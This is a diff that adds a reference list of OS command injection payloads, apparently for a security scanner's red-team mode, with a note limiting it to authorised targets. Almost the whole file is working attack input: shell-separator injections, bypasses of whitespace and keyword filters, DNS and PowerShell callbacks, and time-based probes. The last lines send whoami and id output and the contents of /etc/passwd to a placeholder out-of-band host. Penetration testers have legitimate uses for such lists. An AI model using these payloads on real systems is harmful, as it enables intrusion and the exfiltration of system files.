@@ -1,0 +1,63 @@
+# OS Command Injection — payloads & bypasses
+# Authorised targets only. The scanner fires the OOB-callback variants automatically
+# under --redteam/--active (deep_cmdi_param → CMDI_OOB_BYPASS); this file is the
+# reference + the extra by-hand variants. Replace OOB with your interactsh/Collaborator
+# host, and TOKEN with a unique marker so a callback is unambiguous.
+#
+# ── Confirm egress (OOB-or-it-didn't-happen) ─────────────────────────────────
+;curl http://TOKEN.OOB/
+|curl http://TOKEN.OOB/
+||curl http://TOKEN.OOB/
+&&curl http://TOKEN.OOB/
+`curl http://TOKEN.OOB/`
+$(curl http://TOKEN.OOB/)
+;wget -q http://TOKEN.OOB/
+# newline / CR injection
+%0acurl http://TOKEN.OOB/
+%0d%0acurl http://TOKEN.OOB/
+#
+# ── Space / whitespace filter bypass ($IFS, tab) ─────────────────────────────
+;curl${IFS}http://TOKEN.OOB/
+;curl$IFS$9http://TOKEN.OOB/
+|curl%09http://TOKEN.OOB/
+;{curl,http://TOKEN.OOB/}
+#
+# ── Keyword / token-break (defeat naive blacklists) ──────────────────────────
+;c\url http://TOKEN.OOB/
+;cu''rl http://TOKEN.OOB/
+;cu""rl http://TOKEN.OOB/
+;/???/c?rl http://TOKEN.OOB/
+;$'\x63url' http://TOKEN.OOB/
+#
+# ── DNS-only egress (HTTP blocked, DNS allowed) ──────────────────────────────
+;nslookup TOKEN.OOB
+|nslookup TOKEN.OOB
+`nslookup TOKEN.OOB`
+$(nslookup TOKEN.OOB)
+;host TOKEN.OOB
+;ping -c1 TOKEN.OOB
+#
+# ── Quote break-out (payload lands inside a quoted shell arg) ────────────────
+';curl http://TOKEN.OOB/;'
+";curl http://TOKEN.OOB/;"
+#
+# ── Windows ──────────────────────────────────────────────────────────────────
+&nslookup TOKEN.OOB
+|powershell -c "curl http://TOKEN.OOB/"
+|powershell iwr http://TOKEN.OOB/
+& ping -n 1 TOKEN.OOB
+#
+# ── Time-based (no OOB path available) — confirm with statistical sampling ────
+;sleep 5
+|sleep 5
+`sleep 5`
+$(sleep 5)
+&&sleep 5
+||sleep 5
+%0asleep 5
+;ping -c 5 127.0.0.1
+#
+# ── Proof (after a callback fires, upgrade to data) ──────────────────────────
+;curl http://TOKEN.OOB/$(whoami)
+;curl http://TOKEN.OOB/$(id|base64)
+;curl -d @/etc/passwd http://TOKEN.OOB/
